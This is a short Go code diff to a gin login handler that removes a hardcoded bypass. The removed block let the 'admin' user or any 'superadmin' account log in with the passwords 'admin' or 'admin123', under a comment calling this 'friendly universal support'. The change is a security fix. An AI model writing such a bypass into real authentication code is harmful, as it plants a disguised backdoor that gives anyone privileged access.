@@ -32,13 +32,6 @@ func HandleLogin(c *gin.Context) {
 	}
 
 	validPass := auth.CheckPasswordHash(req.Password, user.PasswordHash)
-	// Friendly universal support: allow 'admin' / 'admin' or 'admin123' for standard superadmin
-	if !validPass && (user.Username == "admin" || user.Role == "superadmin") {
-		if req.Password == "admin" || req.Password == "admin123" {
-			validPass = true
-		}
-	}
-
 	if !validPass {
 		c.JSON(http.StatusUnauthorized, gin.H{"error": "Invalid username or password"})
 		return
